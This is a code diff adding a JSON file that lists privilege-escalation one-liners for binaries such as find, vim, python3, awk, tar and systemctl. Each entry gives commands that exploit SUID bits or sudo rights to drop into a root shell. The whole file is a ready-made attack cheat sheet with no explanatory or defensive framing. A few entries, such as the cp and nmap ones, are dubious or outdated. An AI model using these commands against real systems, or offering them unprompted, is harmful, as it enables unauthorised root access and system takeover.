@@ -1,0 +1,12 @@
+{
+  "find": {"suid": "find . -exec /bin/sh -p \\; -quit", "sudo": "sudo find . -exec /bin/sh \\; -quit"},
+  "vim": {"suid": "vim -c ':py3 import os; os.execl(\"/bin/sh\",\"sh\",\"-pc\",\"reset; exec sh -p\")'", "sudo": "sudo vim -c ':!/bin/sh'"},
+  "python3": {"suid": "python3 -c 'import os; os.execl(\"/bin/sh\",\"sh\",\"-p\")'", "sudo": "sudo python3 -c 'import os; os.execl(\"/bin/sh\",\"sh\")'"},
+  "nmap": {"suid": "nmap --interactive  (then !sh)", "sudo": "sudo nmap --interactive"},
+  "less": {"suid": "less /etc/profile  (then !sh)", "sudo": "sudo less /etc/profile"},
+  "cp": {"suid": "cp /bin/sh /tmp/sh; chmod +s /tmp/sh"},
+  "bash": {"suid": "bash -p"},
+  "awk": {"suid": "awk 'BEGIN {system(\"/bin/sh -p\")}'", "sudo": "sudo awk 'BEGIN {system(\"/bin/sh\")}'"},
+  "tar": {"sudo": "sudo tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh"},
+  "systemctl": {"suid": "systemctl link /tmp/evil.service (custom unit)", "sudo": "sudo systemctl link /tmp/evil.service"}
+}
